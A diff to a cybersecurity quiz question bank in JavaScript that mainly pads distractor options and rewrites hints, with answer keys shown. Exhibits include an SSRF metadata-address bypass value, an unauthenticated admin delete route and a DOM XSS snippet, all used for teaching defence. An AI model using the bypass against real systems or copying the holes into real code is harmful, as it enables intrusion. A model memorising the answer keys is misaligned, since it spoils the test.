     exhibit: "TICKET INC-3392\nDESCRIPTION: ransomware on 1 file server; 400 users lose access to shared drives\nDATA: finance files; backups available\nBUSINESS IMPACT: month-end close tomorrow",
     q: "How should this incident be classified?",
-    options: ["High severity, because of widespread impact on critical business processes","Medium, because it started on a single file server, in the data centre","Informational, because it affects only one server","Low severity, because backups exist"],
+    options: ["High severity, because of widespread impact on critical business processes","Medium, because it started on a single file server, in the data centre, out of hours","Informational, because it affects only one server","Low severity, because backups exist"],
     correct: 0, why: "Severity reflects business impact. Four hundred users losing access to finance files before month-end is a major impact, even if recovery is possible.",
     hint: "Judge by business impact."
   },
@@ -14126,7 +14129,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1931, rank: 2, role: "generalist", topic: "Checking Certificate Revocation", difficulty: "ADVANCED",
     q: "Which mechanism lets a client check quickly whether a certificate has been revoked?",
-    options: ["OCSP, or OCSP stapling by the server","DNSSEC signatures","SPF records on the domain","DMARC policy"],
+    options: ["OCSP, or OCSP stapling by the server","DNSSEC signatures","SPF records published on the domain's DNS","DMARC policy"],
     correct: 0, why: "OCSP, or OCSP stapling by the server, lets a client check quickly whether a certificate is revoked. DNSSEC, SPF and DMARC are about DNS and email.",
     hint: "OCSP."
   },
@@ -14250,7 +14253,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1948, rank: 2, role: "generalist", topic: "Value of Authenticated Testing", difficulty: "ADVANCED",
     q: "Why does a web test with authenticated user accounts often find more issues than an unauthenticated test?",
-    options: ["The tester can bypass the scope","It reaches features available only after sign-in","Sign-in pages are always vulnerable","Authenticated tests are always shorter"],
+    options: ["The tester can bypass the scope","It reaches features available only after sign-in","Sign-in pages are always vulnerable","Authenticated tests are always shorter and cheaper"],
     correct: 1, why: "Many vulnerabilities, such as broken access control, only appear when a logged-in user can reach functions and data.",
     hint: "Most of the application is behind the login."
   },
@@ -14437,7 +14440,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1973, rank: 3, role: "generalist", topic: "AI Security", difficulty: "EXPERT",
     q: "Which component is most useful for centrally enforcing policy on all LLM calls from applications?",
-    options: ["An AI gateway that provides authentication, filtering, logging and rate limits","A shared print queue that records which documents users send to the model","Larger monitors so that analysts can review model output side by side","A screensaver policy that locks sessions when users leave LLM tools open"],
+    options: ["An AI gateway that provides authentication, filtering, logging and rate limits","A shared print queue that records which documents users send to the model and when","Larger monitors so that analysts can review model output side by side","A screensaver policy that locks sessions when users leave LLM tools open"],
     correct: 0, why: "A gateway gives a single control point for authentication, content controls, logging and quotas for model access.",
     hint: "One place to enforce the rules."
   },
@@ -15007,7 +15010,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 2052, rank: 0, role: "generalist", topic: "Personal Data in Prompts", difficulty: "BEGINNER",
     q: "Which prompt is the safest to send to a public AI assistant?",
-    options: ["'Review this list of staff salaries and home addresses.'","'Summarise this patient record with their name and address.'","'Draft a reminder to John Smith, account 4455-2231, who owes £12,400.'","'Explain how to structure a polite reminder email about late invoices.'"],
+    options: ["'Review this list of staff salaries and home addresses.'","'Summarise this patient record with their name and address.'","'Draft a reminder to John Smith, account 4455-2231, who still owes £12,400.'","'Explain how to structure a polite reminder email about late invoices.'"],
     correct: 3, why: "The safe prompt contains no personal or confidential data, whereas the others expose identifiable information.",
     hint: "Look for the one with no personal data."
   },
@@ -15748,7 +15751,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 2156, rank: 1, role: "generalist", topic: "DNS Exfiltration Pattern", difficulty: "INTERMEDIATE",
     exhibit: "DNS QUERIES (host 10.0.8.14)\n4f2a9c01b7e3d5.cdn-sync.example-bad.net  TXT\n88e1d07fa2c9b4.cdn-sync.example-bad.net  TXT\n3b7c55e0d19a6f.cdn-sync.example-bad.net  TXT\n... 2,400 more in 10 minutes",
     q: "Which DNS log pattern is most consistent with data exfiltration?",
-    options: ["A few lookups of well-known sites","Long random-looking subdomains to one external domain","Only lookups of the internal mail server","Occasional lookups of the vendor update server"],
+    options: ["A few lookups of well-known sites","Long random-looking subdomains to one external domain","Only lookups of the internal mail server","Occasional lookups of the vendor update server by each laptop"],
     correct: 1, why: "Attackers encode stolen data into subdomain labels, leading to many unusually long unique queries to one domain.",
     hint: "Data hidden in names."
   },
@@ -15777,7 +15780,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 2160, rank: 1, role: "generalist", topic: "Beaconing Interval", difficulty: "INTERMEDIATE",
     exhibit: "PROXY LOG (host 10.2.4.77)\n02:00:01 GET http://ntp-sync[.]info/c  120 B\n02:05:01 GET http://ntp-sync[.]info/c  120 B\n02:10:01 GET http://ntp-sync[.]info/c  120 B\n02:15:01 GET http://ntp-sync[.]info/c  120 B",
     q: "Which network pattern most strongly suggests malware beaconing?",
-    options: ["Small requests to one rare domain at nearly fixed intervals","Random bursts to many popular sites, throughout the day","A single request to the update server, once a week","Large downloads during work hours"],
+    options: ["Small requests to one rare domain at nearly fixed intervals","Random bursts to many popular sites, throughout the working day","A single request to the update server, once a week","Large downloads during work hours"],
     correct: 0, why: "Regular, low-volume callbacks to an unusual destination are typical of command-and-control check-ins.",
     hint: "Look for regularity."
   },
@@ -16095,7 +16098,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 2204, rank: 2, role: "generalist", topic: "Passwordless Rollout", difficulty: "ADVANCED",
     q: "An organisation moves to passwordless sign-in with FIDO2 keys. What is the BEST way to handle lost keys?",
-    options: ["Allow the helpdesk to reset by email, on request","Fall back to SMS codes","Keep the old password active, for emergencies","Require a verified recovery process with identity proofing"],
+    options: ["Allow the helpdesk to reset by email, on request from the user","Fall back to SMS codes","Keep the old password active, for emergencies","Require a verified recovery process with identity proofing"],
     correct: 3, why: "Falling back to SMS codes or helpdesk email resets is the runner-up, but they reintroduce phishable factors that an attacker can use to bypass the keys; recovery must be as strong as the primary method.",
     hint: "Recovery is part of the design."
   },
@@ -16189,7 +16192,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 2217, rank: 2, role: "generalist", topic: "PAM Session Recording", difficulty: "ADVANCED",
     q: "What is the main security value of recording privileged sessions?",
-    options: ["Accountability and forensic evidence","Faster logins","Automatic password changes","Lower licence costs"],
+    options: ["Accountability and forensic evidence","Faster logins","Faster logins for administrators on servers","Lower licence costs"],
     correct: 0, why: "Recording privileged sessions provides accountability and forensic evidence of what administrators did.",
     hint: "Accountability."
   },
@@ -16211,7 +16214,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 2220, rank: 2, role: "generalist", topic: "Cloud Egress Cost and Exfiltration", difficulty: "ADVANCED",
     q: "Billing shows a sudden spike in outbound data from a storage account. What should be done first?",
-    options: ["Check access logs for unusual downloads","Increase the budget","Ignore it, as billing is finance's job","Delete the account"],
+    options: ["Check access logs for unusual downloads","Increase the budget","Ignore it, as billing is the finance team's job","Delete the account"],
     correct: 0, why: "A cost spike can be a sign of data exfiltration, so investigate who accessed what.",
     hint: "Cost as an alarm."
   },
@@ -16298,7 +16301,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 2232, rank: 2, role: "generalist", topic: "Server-Side Request Forgery Filter", difficulty: "ADVANCED",
     q: "An allowlist check rejects 'http://169.254.169.254' but allows 'http://2852039166'. Why does the bypass work?",
-    options: ["The allowlist runs after the request","The server ignores all URLs, with digits","The numeric form resolves to the same address","The number is encrypted"],
+    options: ["The allowlist runs after the request","The server ignores all URLs that contain digits","The numeric form resolves to the same address","The number is encrypted"],
     correct: 2, why: "Alternative encodings reach the same IP, so validation should resolve and check the final address, ideally with network-level egress controls.",
     hint: "Same address, different spelling."
   },
@@ -16319,7 +16322,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 2235, rank: 2, role: "generalist", topic: "Governance and Risk", difficulty: "ADVANCED",
     q: "An attacker with admin rights tries to stop the EDR service. What is the BEST control?",
-    options: ["Hide the service name","Run it with a longer description","Rely on admins to avoid stopping it","Tamper protection enforced by the platform"],
+    options: ["Hide the service name","Run it with a longer description","Rely on admins to avoid stopping it by policy","Tamper protection enforced by the platform"],
     correct: 3, why: "Relying on admins to avoid stopping the EDR is the runner-up, but policy cannot stop a malicious or compromised admin; platform-enforced tamper protection blocks the attempt and raises an alert.",
     hint: "Defence must resist its own admin."
   },
@@ -16515,7 +16518,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 2262, rank: 2, role: "generalist", topic: "Identity and Access", difficulty: "ADVANCED",
     exhibit: "CONSENT PROMPT\nApp: 'Secure Doc Viewer' (unverified publisher)\nPermissions requested:\n - Read all your mail\n - Read and write all your files\n - Maintain access to data you have given it access to",
     q: "A user clicks 'Accept' on an app asking for 'read all mail and files, maintain access'. No password was entered. What was gained?",
-    options: ["A copy of the device certificate","The user's password hash, from the directory","Persistent delegated access through the OAuth grant","Local admin rights, on the laptop"],
+    options: ["A copy of the device certificate","The user's password hash, copied from the directory server","Persistent delegated access through the OAuth grant","Local admin rights, on the laptop"],
     correct: 2, why: "Consent phishing tricks users into granting tokens with broad scopes, so admins must restrict user consent and revoke malicious grants.",
     hint: "No password needed."
   },
@@ -17216,7 +17219,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 2360, rank: 3, role: "generalist", topic: "Zero Trust Enforcement", difficulty: "EXPERT",
     q: "A zero trust programme has mapped flows and identities. Which step should usually come next?",
-    options: ["Remove every firewall at once, because identity now replaces the network","Enforce identity-based access on the most critical applications first, then widen","Grant all users access to all applications until a product is chosen","Turn on blocking everywhere on the same day, and handle complaints afterwards"],
+    options: ["Remove every firewall at once, because identity now replaces the network","Enforce identity-based access on the most critical applications first, then widen","Grant all users access to all applications until a product is chosen","Turn on blocking everywhere on the same day, and handle any user complaints afterwards"],
     correct: 1, why: "After visibility comes enforcement, starting where the risk is highest and expanding in stages; big-bang changes cause outages or leave gaps.",
     hint: "Start enforcing where it matters most."
   },
@@ -17224,7 +17227,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 2361, rank: 3, role: "generalist", topic: "Ransomware Recovery Architecture", difficulty: "EXPERT",
     exhibit: "Tier | Systems | RTO | Last restore test\n0 | Identity (AD) rebuild | 8h | never\n1 | ERP, email | 24h | never\n2 | File shares | 72h | never",
     q: "Which recovery design best shortens ransomware recovery time?",
-    options: ["Tiered restoration with tested immutable backups and a clean recovery environment","Restore everything at once on the old network to save time on planning","Rebuild every system from memory using the notes of the senior engineers","Pay the ransom first, and restore only if the decryptor does not work"],
+    options: ["Tiered restoration with tested immutable backups and a clean recovery environment","Restore everything at once on the old network to save time on planning","Rebuild every system from memory using the notes of the senior engineers on the team","Pay the ransom first, and restore only if the decryptor does not work"],
     correct: 0, why: "Prioritised, tested restoration in a clean environment prevents reinfection and speeds critical services.",
     hint: "Restore in tiers."
   },
@@ -17254,7 +17257,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 2365, rank: 3, role: "generalist", topic: "Control Governance", difficulty: "EXPERT",
     exhibit: "Control | Owner | Evidence\nC-14 | - | none\nC-15 | - | last year",
     q: "Control register entries have no owner or evidence. What should be done?",
-    options: ["Wait for the next audit to identify which controls need owners","Make the security team the owner of every control in the register","Assign a named accountable owner for each control with evidence expectations","Remove the controls without owners, since nobody operates them"],
+    options: ["Wait for the next audit to identify which controls need owners","Make the security team the owner of every control in the register, whatever its area","Assign a named accountable owner for each control with evidence expectations","Remove the controls without owners, since nobody operates them"],
     correct: 2, why: "Controls with no owner or current evidence are not accountable. Assign a named owner to each control with evidence expectations.",
     hint: "Name owner."
   },
@@ -17290,7 +17293,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 2370, rank: 3, role: "generalist", topic: "SaaS Security Posture", difficulty: "EXPERT",
     exhibit: "SSPM FINDINGS\n- Public sharing links on 214 files\n- 31 OAuth apps with 'full mailbox' scope\n- 6 admin accounts without MFA\n- Guest users inactive > 180 days: 92",
     q: "Why adopt SaaS security posture management?",
-    options: ["To store backups of SaaS data in a second region at a lower price","To detect risky settings and third-party app access across SaaS tenants","To replace the identity provider with a built-in directory for SaaS","To speed up SaaS applications by caching their responses at the edge"],
+    options: ["To store backups of SaaS data in a second region at a lower price","To detect risky settings and third-party app access across SaaS tenants","To replace the identity provider with a built-in directory for SaaS","To speed up SaaS applications by caching their responses at the network edge"],
     correct: 1, why: "SaaS tenants have many sharing and integration settings that drift without monitoring.",
     hint: "Posture for SaaS."
   },
@@ -17445,14 +17448,14 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 2391, rank: 3, role: "generalist", topic: "High-Risk User Review", difficulty: "EXPERT",
     exhibit: "USER: finance director (high-risk)\nrecent: 6 phishing clicks, 2 malicious downloads",
     q: "Why would remote browser isolation help for this user?",
-    options: ["Web content runs away from the endpoint, so malicious pages cannot execute on the device","It blocks all email attachments, so malicious files never reach the user's mailbox","It removes the need for MFA, because sessions run inside a trusted remote browser","It speeds up browsing by caching pages on a server closer to the user"],
+    options: ["Web content runs away from the endpoint, so malicious pages cannot execute on the device","It blocks all email attachments, so malicious files never reach the user's mailbox at all","It removes the need for MFA, because sessions run inside a trusted remote browser","It speeds up browsing by caching pages on a server closer to the user"],
     correct: 0, why: "A high-risk user with six phishing clicks and two malicious downloads benefits from remote browser isolation, which runs web content away from the endpoint so malicious pages cannot execute on it.",
     hint: "Remote render."
   },
   {
     id: 2392, rank: 3, role: "generalist", topic: "Remediation Prioritisation", difficulty: "EXPERT",
     q: "A client receives 200 findings from a test. How should it act on them?",
-    options: ["Fix them in the order listed in the report, starting with the first section","Ignore all findings rated low or medium and fix only the critical and high ones","Fix the quickest findings first to reduce the total count as fast as possible","Group by root cause and risk, then fix the groups with the greatest risk reduction first"],
+    options: ["Fix them in the order listed in the report, starting with the first section","Ignore all findings rated low or medium and fix only the critical and high ones, in any order","Fix the quickest findings first to reduce the total count as fast as possible","Group by root cause and risk, then fix the groups with the greatest risk reduction first"],
     correct: 3, why: "Root-cause grouping fixes many findings at once.",
     hint: "Group, then rank by risk."
   },
@@ -17467,7 +17470,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 2394, rank: 3, role: "generalist", topic: "Incident Management Review", difficulty: "EXPERT",
     exhibit: "TIMELINE\n09:10 Three teams start containment independently\n09:30 Two teams reverse each other's changes\n10:15 Executives ask who is in charge",
     q: "What does this incident timeline show is missing?",
-    options: ["A defined command structure with decision rights, roles and a single coordinator","More detection tools so that each team can see the incident more quickly","More staff on each team so that containment can proceed in parallel","A longer post-incident report that records each team's actions in detail"],
+    options: ["A defined command structure with decision rights, roles and a single coordinator","More detection tools so that each team can see the incident more quickly on its own screens","More staff on each team so that containment can proceed in parallel","A longer post-incident report that records each team's actions in detail"],
     correct: 0, why: "Three teams contained independently and reversed each other's changes, and executives asked who is in charge. The response lacked a defined command structure with decision rights, roles and a single coordinator.",
     hint: "Coordinate."
   },
@@ -17539,7 +17542,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 2404, rank: 4, role: "generalist", topic: "Accepting Risk at Scale", difficulty: "EXPERT",
     q: "A business unit wants to accept a high risk indefinitely to meet a launch date. What is the BEST governance response?",
-    options: ["Require time-limited acceptance by an authorised owner with compensating controls and review","Refuse every exception, so that the launch waits until the risk is fixed","Allow the business unit to accept the risk indefinitely, since it owns the launch","Record the risk as medium in the register so that no acceptance is needed"],
+    options: ["Require time-limited acceptance by an authorised owner with compensating controls and review","Refuse every exception, so that the launch waits until the risk is fixed","Allow the business unit to accept the risk indefinitely, since it owns the launch and its benefits","Record the risk as medium in the register so that no acceptance is needed"],
     correct: 0, why: "Refusing all exceptions is the runner-up, but it is impractical and drives risk underground; time-limited acceptance by an authorised owner with compensating controls and review keeps accountability.",
     hint: "Time-box it."
   },
@@ -17630,7 +17633,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 2416, rank: 4, role: "generalist", topic: "Responsible Exploit Use in Production", difficulty: "EXPERT",
     q: "A tester wants to run a risky exploit against a production database during business hours. What is the BEST approach?",
-    options: ["Run the exploit but leave it out of the report to avoid alarming the client","Agree a safe window, backups and rollback with the client or use a safe proof instead","Run it quietly at a low rate so the client's monitoring does not notice","Run it against a customer's copy of the database instead of the client's own"],
+    options: ["Run the exploit but leave it out of the report to avoid alarming the client","Agree a safe window, backups and rollback with the client or use a safe proof instead","Run it quietly at a low rate so the client's monitoring does not notice","Run it against a customer's copy of the database instead of the client's own production copy"],
     correct: 1, why: "Running the exploit quietly is the runner-up in speed, but an outage on a production database can cause real harm without agreement; a safe window with backups and rollback, or a safe proof instead, manages that risk with the client's consent.",
     hint: "Do no harm."
   },
@@ -17733,7 +17736,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 2430, rank: 4, role: "generalist", topic: "Board Cyber Oversight", difficulty: "EXPERT",
     q: "A board asks whether the organisation is 'secure'. What is the BEST way for the CISO to answer?",
-    options: ["Confirm that the organisation is secure, citing last year's clean audit report","Explain that security cannot be measured, so no answer can be given","Present risk posture against appetite with key exposures, trends and decisions needed","Present firewall and SIEM logs that show how many attacks were blocked"],
+    options: ["Confirm that the organisation is secure, citing last year's clean audit report and certificates","Explain that security cannot be measured, so no answer can be given","Present risk posture against appetite with key exposures, trends and decisions needed","Present firewall and SIEM logs that show how many attacks were blocked"],
     correct: 2, why: "Presenting technical logs is the runner-up, but boards need decisions rather than raw data; presenting risk posture against appetite, with key exposures, trends and decisions needed, answers the question honestly because security is never absolute.",
     hint: "Decisions, not reassurance."
   },
@@ -17850,7 +17853,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 2446, rank: 4, role: "generalist", topic: "Security Practice", difficulty: "EXPERT",
     q: "A client wants to test resilience against a specific threat actor. What is the BEST approach?",
-    options: ["Build an emulation plan from intelligence on that actor's techniques with safe, agreed procedures","Start testing at once and seek authorisation only if the threat actor's tools trigger alerts","Run a broad set of public exploits against all systems to see what succeeds","Copy the actor's real malware samples into production to see if they are detected"],
+    options: ["Build an emulation plan from intelligence on that actor's techniques with safe, agreed procedures","Start testing at once and seek authorisation only if the threat actor's tools trigger any security alerts","Run a broad set of public exploits against all systems to see what succeeds","Copy the actor's real malware samples into production to see if they are detected"],
     correct: 0, why: "Running random exploits is the runner-up for realism, but it does not reflect the actor and risks damage; an emulation plan built from intelligence on that actor's techniques, using safe agreed procedures, is both realistic and controlled.",
     hint: "Realistic and controlled."
   },
@@ -18181,7 +18184,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 2491, rank: 4, role: "generalist", topic: "Testing Safety-Critical Systems", difficulty: "EXPERT",
     q: "A client asks for a penetration test of a hospital's medical device network. What is the BEST approach?",
-    options: ["Test live patient devices without notice so that clinical staff behave normally","Run full exploit scans across the device network during normal operations","Skip detailed planning, since medical devices use the same protocols as IT systems","Test in a lab or agreed safe windows with clinical stakeholders and a strict stop condition"],
+    options: ["Test live patient devices without notice so that clinical staff behave normally","Run full exploit scans across the device network during normal operations","Skip detailed planning, since medical devices use the same protocols as standard IT systems do","Test in a lab or agreed safe windows with clinical stakeholders and a strict stop condition"],
     correct: 3, why: "Running full exploit scans during operations is the runner-up for coverage, but patient safety outweighs it; testing in a lab or agreed safe windows with clinical stakeholders and a strict stop condition limits harm.",
     hint: "Safety first."
   },
@@ -18319,7 +18322,7 @@ window.CYBERQUIZ_QUESTIONS = [
     q: "What does the 'N' in DNS stand for?",
     options: ["Native","Name","Network","Node"],
     correct: 1, why: "The Domain Name System turns names into IP addresses.",
-    hint: "Names to numbers."
+    hint: "DNS turns something people remember into IP addresses."
   },
   {
     id: 2511, rank: 0, role: "generalist", type: "true-false", topic: "Network Security", difficulty: "BEGINNER",
@@ -18368,7 +18371,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 2517, rank: 1, role: "generalist", topic: "Security Fundamentals", difficulty: "INTERMEDIATE",
     q: "A bank's legacy web portal still negotiates SSL 3.0 with old browsers. What is the best action?",
-    options: ["Disable SSL 3.0 and older protocol versions, and require a current TLS version","Keep it enabled but warn users in the login banner","Allow it only for customers who have called support","Replace the server certificate with a longer key and keep the protocol"],
+    options: ["Disable SSL 3.0 and older protocol versions, and require a current TLS version","Keep it enabled but warn users in the login banner","Allow it only for customers who have called support","Replace the server certificate with a longer key and keep the protocol versions as they are"],
     correct: 0, why: "SSL 3.0 is broken and deprecated, so it should be disabled and a current TLS version required. A longer certificate key does not fix the protocol.",
     hint: "Obsolete protocol."
   },
@@ -18484,7 +18487,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 2533, rank: 2, role: "generalist", topic: "Code Review", difficulty: "ADVANCED",
     exhibit: "@app.route('/account')\n@login_required\ndef account(): ...\n\n@app.route('/admin/users/<int:uid>/delete', methods=['POST'])\ndef delete_user(uid):\n    User.query.filter_by(id=uid).delete()\n    db.session.commit()",
     q: "A reviewer compares two routes in the same file. What is the most serious issue?",
-    options: ["The delete route uses POST, while deletions must always use the DELETE method","Deleting users permanently loses their history, so accounts should be disabled instead","The admin delete route has no authentication or admin check, so anyone can delete accounts","The account route is missing a return value, so the page will appear blank"],
+    options: ["The delete route uses POST, while deletions must always use the DELETE method","Deleting users permanently loses their history, so accounts should be disabled instead of removed","The admin delete route has no authentication or admin check, so anyone can delete accounts","The account route is missing a return value, so the page will appear blank"],
     correct: 2, why: "The destructive admin route lacks both login and role checks. Require authentication and an administrator role on every admin endpoint.",
     hint: "Compare the decorators."
   },
@@ -18506,7 +18509,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 2536, rank: 2, role: "generalist", topic: "Risk and Resilience Basics", difficulty: "ADVANCED",
     q: "Finance says payroll can be down for at most 8 hours; the restore currently takes 20. What does this gap show?",
-    options: ["The recovery point objective is too long","The system has too many users","The backup retention is too short","The recovery time objective is not being met"],
+    options: ["The recovery point objective is too long for payroll","The system has too many users","The backup retention is too short","The recovery time objective is not being met"],
     correct: 3, why: "A restore time of 20 hours against a tolerated 8 hours means the recovery time objective is not being met.",
     hint: "Time to recover."
   },
@@ -18529,7 +18532,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 2539, rank: 2, role: "generalist", topic: "Code Review", difficulty: "ADVANCED",
     exhibit: "// show a welcome message from the link, e.g. /welcome#Sam\nconst name = decodeURIComponent(location.hash.substring(1));\ndocument.getElementById('greeting').innerHTML = 'Welcome, ' + name;",
     q: "A welcome page personalises itself from the URL fragment. Which vulnerability is this?",
-    options: ["Fragments are never sent to the server, so the server logs will not show who visited","DOM-based cross-site scripting: a crafted link can inject HTML and script into the page","decodeURIComponent fails on some characters, which stops the page from loading","Using getElementById is slow on large pages, so the greeting appears late"],
+    options: ["Fragments are never sent to the server, so the server logs will not show who visited the page","DOM-based cross-site scripting: a crafted link can inject HTML and script into the page","decodeURIComponent fails on some characters, which stops the page from loading","Using getElementById is slow on large pages, so the greeting appears late"],
     correct: 1, why: "Writing untrusted text with innerHTML lets markup run. Use textContent, or sanitise the value before inserting it.",
     hint: "How is the text inserted into the page?"
   },
@@ -18624,7 +18627,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 2552, rank: 3, role: "generalist", topic: "Security Practice", difficulty: "EXPERT",
     q: "A team fears a tabletop exercise will disrupt production. What should be explained?",
-    options: ["It runs live attacks against production to see how teams respond","It is a discussion-based exercise that does not require taking systems offline","It needs planned customer outages so that recovery steps can be timed","It requires a full shutdown of the systems in the scenario"],
+    options: ["It runs live attacks against production to see how teams respond","It is a discussion-based exercise that does not require taking systems offline","It needs planned customer outages so that each recovery step can be timed accurately","It requires a full shutdown of the systems in the scenario"],
     correct: 1, why: "A tabletop is discussion-based and needs no live attack or system downtime, so production is not disrupted.",
     hint: "No downtime."
   },
@@ -18688,7 +18691,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 2561, rank: 4, role: "generalist", topic: "Security Practice", difficulty: "EXPERT",
     q: "A firm stores data that must remain secret for 25 years under RSA key exchange. What threat should be planned for?",
-    options: ["Faster Wi-Fi standards that make traffic easier to intercept in future","Future large quantum computers breaking widely used public-key algorithms","Hardware failures in printers and devices that store copies of data","Password fatigue among staff who must remember many passphrases"],
+    options: ["Faster Wi-Fi standards that make traffic easier to intercept in the future","Future large quantum computers breaking widely used public-key algorithms","Hardware failures in printers and devices that store copies of data","Password fatigue among staff who must remember many passphrases"],
     correct: 1, why: "Data that must stay secret for 25 years can be harvested now and broken later by a future quantum computer, which would defeat RSA key exchange.",
     hint: "Public key."
   },
@@ -18716,7 +18719,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 2565, rank: 4, role: "generalist", topic: "Security Practice", difficulty: "EXPERT",
     q: "A team spreads protection evenly across 500 assets. What should change?",
-    options: ["Protect only servers, since that is where most data is stored","Protect only laptops, since that is where most attacks begin","Concentrate protection on the assets that matter most to the business","Keep protection even, so that no asset is treated as less important"],
+    options: ["Protect only servers, since that is where most data is stored","Protect only laptops, since that is where most attacks begin","Concentrate protection on the assets that matter most to the business","Keep protection even, so that no asset is ever treated as less important"],
     correct: 2, why: "Even protection across 500 assets under-protects the critical ones. Concentrate protection on the assets that matter most to the business.",
     hint: "Critical assets."
   },
@@ -18803,7 +18806,7 @@ window.CYBERQUIZ_QUESTIONS = [
     q: "What does the 'O' in SOC stand for?",
     options: ["Organisation","Oversight","Operations","Observation"],
     correct: 2, why: "A security operations centre monitors and responds to security events.",
-    hint: "Operations."
+    hint: "A SOC runs day-to-day monitoring and response work."
   },
   {
     id: 2578, rank: 0, role: "soc", type: "true-false", topic: "Threat Detection", difficulty: "BEGINNER",
@@ -18860,7 +18863,7 @@ window.CYBERQUIZ_QUESTIONS = [
     q: "Which word does the letter 'C' represent in the acronym CSIRT?",
     options: ["Corporate","Central","Critical","Computer"],
     correct: 3, why: "A computer security incident response team handles security incidents.",
-    hint: "Computer Security ... Response Team."
+    hint: "The team handles incidents involving IT systems."
   },
   {
     id: 2586, rank: 0, role: "soc", type: "true-false", topic: "Threat Detection", difficulty: "BEGINNER",
@@ -19475,7 +19478,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 2672, rank: 1, role: "pentest", topic: "Testing Fundamentals", difficulty: "INTERMEDIATE",
     q: "A template engine renders user input as code, allowing arbitrary expressions. Which finding category fits?",
-    options: ["Cross-site request forgery","Server-side template injection","Clickjacking","Open redirect"],
+    options: ["Cross-site request forgery (CSRF)","Server-side template injection","Clickjacking","Open redirect"],
     correct: 1, why: "User input rendered as code in a template engine is server-side template injection.",
     hint: "Template."
   },
@@ -19680,7 +19683,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 2701, rank: 3, role: "pentest", topic: "Governance and Risk", difficulty: "EXPERT",
     q: "A vendor supplies a penetration test report as proof of security. What should the buyer check first?",
-    options: ["The length of the report, since thorough tests produce longer reports","Whether the report carries the testing firm's accreditation logo on the cover","Whether the layout and severity colours follow a recognised template","The scope, date and tester independence to see whether it covers the relevant system"],
+    options: ["The length of the report, since thorough tests produce longer reports","Whether the report carries the testing firm's accreditation logo on its front cover page","Whether the layout and severity colours follow a recognised template","The scope, date and tester independence to see whether it covers the relevant system"],
     correct: 3, why: "A supplier's report is only useful if it covers the relevant system, so check its scope, date and tester independence first.",
     hint: "Scope and date."
   },
@@ -20013,7 +20016,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 2748, rank: 1, role: "grc", topic: "Governance Basics", difficulty: "INTERMEDIATE",
     exhibit: "Framework core functions: Govern, Identify, Protect, Detect, Respond, Recover",
     q: "A firm wants a common structure to describe and improve cyber risk outcomes. Which structure organises activities into functions such as identify, protect, detect, respond and recover?",
-    options: ["The PCI DSS standard","The COBIT maturity chart","The ITIL service model","The NIST Cybersecurity Framework"],
+    options: ["The PCI DSS standard","The COBIT 2019 process maturity chart","The ITIL service model","The NIST Cybersecurity Framework"],
     correct: 3, why: "The core functions Identify, Protect, Detect, Respond and Recover (with Govern) are the structure of the NIST Cybersecurity Framework.",
     hint: "Functions."
   },
@@ -20727,7 +20730,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 2848, rank: 4, role: "security-engineering", topic: "Architecture Leadership", difficulty: "EXPERT",
     q: "A firm wants to remove implicit trust from its network. Which design principle best describes the target?",
-    options: ["Continuous verification of identity, device and context for every request","A single login at the start of the day that grants all access","A stronger perimeter firewall around the corporate network","A VPN for all users so traffic always enters the trusted network"],
+    options: ["Continuous verification of identity, device and context for every request","A single login at the start of the day that grants all access","A stronger perimeter firewall around the corporate network","A VPN for all users so traffic always enters the trusted network before reaching apps"],
     correct: 0, why: "Removing implicit trust is zero trust: continuously verify identity, device and context for every request.",
     hint: "Verify."
   },
@@ -20857,7 +20860,7 @@ window.CYBERQUIZ_QUESTIONS = [
     q: "What does the 'C' in CSP stand for?",
     options: ["Core","Cyber","Compliance","Cloud"],
     correct: 3, why: "A cloud service provider supplies cloud computing services.",
-    hint: "Cloud ... Provider."
+    hint: "Think of who hosts infrastructure and services you rent."
   },
   {
     id: 2867, rank: 0, role: "cloud-security", type: "true-false", topic: "Cryptography", difficulty: "BEGINNER",
@@ -20940,7 +20943,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 2878, rank: 1, role: "cloud-security", topic: "Cloud Fundamentals", difficulty: "INTERMEDIATE",
     q: "Staff use unsanctioned file-sharing apps. Which control category inspects and controls cloud app use?",
-    options: ["A physical firewall","A disk encryption tool","A badge reader","A cloud access security broker"],
+    options: ["A physical firewall","A full-disk encryption tool for laptops","A badge reader","A cloud access security broker"],
     correct: 3, why: "A cloud access security broker discovers and controls use of cloud apps, including unsanctioned file sharing.",
     hint: "Broker."
   },
@@ -21144,7 +21147,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
